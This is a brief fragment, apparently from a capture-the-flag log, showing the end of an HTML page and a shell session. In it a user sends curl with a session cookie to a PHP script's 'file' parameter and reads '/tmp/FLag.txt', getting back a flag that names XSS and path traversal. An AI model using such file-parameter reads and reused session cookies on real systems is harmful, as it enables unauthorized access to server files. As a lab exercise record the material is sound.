+    <h3>ไฟล์ตัวอย่าง</h3>
+    <a href="?file=note.txt" style="text-decoration: none;">📄 note.txt</a>
+</div>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" "http://157.85.110.73/mod.php?file=/tmp/FLag.txt"
+SWU{X55_@nd_PaTh_Tr@versa1}
+[winternight@WinterNight01 ~]$
+
+
+
+
+=== END PAYLOAD PHASE ===
